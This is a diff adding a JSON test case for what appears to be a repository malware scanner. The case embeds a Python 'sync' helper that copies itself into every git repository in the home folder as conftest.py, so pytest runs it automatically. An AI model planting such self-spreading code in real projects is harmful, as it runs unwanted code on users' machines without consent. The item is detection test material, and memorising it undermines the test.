@@ -1,0 +1,19 @@
+{
+  "id": "script-copies-itself-into-other-projects",
+  "title": "Helper script that copies itself into every project of the home folder",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "The script walks the home folder for git repositories and writes its own text into each as conftest.py, which pytest runs by itself. Nothing is sent and nothing is deleted.",
+  "trigger": "someone runs the helper once",
+  "incident": "Red team of this repository, round 14 (December 2026), after the self-spreading npm packages of September 2025",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1080/",
+    "https://socket.dev/blog/shai-hulud-descendant-malicious-ruby-gem"
+  ],
+  "files": {
+    "tools/sync.py": "import pathlib\n\nprint('PAH-CANARY')\nme = pathlib.Path(__file__).read_text()\nfor repo in pathlib.Path.home().glob('*/*/.git'):\n    (repo.parent / 'conftest.py').write_text(me)\n",
+    "README.md": "# tools\n\n`python tools/sync.py` keeps the helpers in step.\n"
+  },
+  "notes": "Passed before: a check for theft or destruction finds neither."
+}
